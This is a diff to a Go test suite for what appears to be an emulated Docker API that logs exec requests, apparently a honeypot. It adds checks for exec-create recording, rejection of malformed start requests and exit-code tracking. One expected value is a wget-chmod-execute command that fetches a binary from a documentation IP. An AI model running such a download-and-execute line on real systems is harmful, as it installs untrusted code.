@@ -167,8 +167,33 @@ func TestExecIntoRunningContainer(t *testing.T) {
 		inspect.ExitCode == nil || *inspect.ExitCode != 0 || inspect.ProcessConfig.Entrypoint != "sh" {
 		t.Errorf("exec inspect = %+v, %v", inspect, err)
 	}
-	if runs := rec.all(); len(runs) != 1 || runs[0] != "docker-exec|root|wget -q http://198.51.100.7/x -O /tmp/x; chmod +x /tmp/x; /tmp/x" {
+	if runs := rec.all(); len(runs) != 2 || runs[0] != "docker-exec-create|root|" ||
+		runs[1] != "docker-exec|root|wget -q http://198.51.100.7/x -O /tmp/x; chmod +x /tmp/x; /tmp/x" {
 		t.Errorf("runs = %q", runs)
+	}
+}
+
+func TestExecRejectsMalformedStartAndRemembersExitCode(t *testing.T) {
+	a, rec := testApp(), &recorder{}
+	created := do(a, rec, http.MethodPost, "/containers/cache/exec", "{\"Cmd\":[\"false\"]}")
+	var ex struct{ ID string }
+	if err := json.Unmarshal(created.Body.Bytes(), &ex); err != nil || ex.ID == "" {
+		t.Fatalf("create = %d %s", created.Code, created.Body)
+	}
+	target := "/exec/" + ex.ID
+	if r := do(a, rec, http.MethodPost, target+"/start", "{"); r.Code != http.StatusBadRequest {
+		t.Fatalf("malformed start = %d", r.Code)
+	}
+	req := httptest.NewRequest(http.MethodPost, target+"/start", strings.NewReader("{\"Detach\":true}"))
+	req.RemoteAddr = "203.0.113.9:40000"
+	req = webapp.WithResultRunner(req, func(_, _, _ string) webapp.Result { return webapp.Result{ExitCode: 7} })
+	if r := a.Respond(req, []byte("{\"Detach\":true}"), nil); r.Status != http.StatusOK {
+		t.Fatalf("valid start = %d %s", r.Status, r.Body)
+	}
+	var inspect execInspect
+	if err := json.Unmarshal(do(a, rec, http.MethodGet, target+"/json", "").Body.Bytes(), &inspect); err != nil ||
+		inspect.ExitCode == nil || *inspect.ExitCode != 7 {
+		t.Fatalf("inspect = %+v, %v", inspect, err)
 	}
 }
 
